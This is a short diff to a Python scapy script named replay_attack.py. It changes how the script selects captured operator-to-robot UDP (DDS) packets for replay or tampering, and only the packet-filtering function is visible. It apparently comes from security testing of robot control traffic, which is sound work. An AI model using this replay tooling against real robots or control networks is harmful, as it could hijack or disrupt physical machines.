@@ -16,15 +16,16 @@ Usage:  python3 replay_attack.py <pcap> replay|tamper [count]
 import sys
 from scapy.all import rdpcap, sendp, Ether, IP, UDP, Raw
 
-ROBOT_IP = "10.98.0.1"
+OPERATOR_IP = "10.98.0.2"
 IFACE = "eth0"
 
 
 def cmd_packets(pcap):
-    """The UDP packets that went to the robot, in capture order."""
+    """The UDP packets the operator sent, in capture order (keep whatever
+    destination they had: DDS data is unicast to the robot, discovery is multicast)."""
     out = []
     for pkt in rdpcap(pcap):
-        if UDP in pkt and IP in pkt and pkt[IP].dst == ROBOT_IP and Raw in pkt:
+        if UDP in pkt and IP in pkt and pkt[IP].src == OPERATOR_IP and Raw in pkt:
             out.append(pkt)
     return out
 
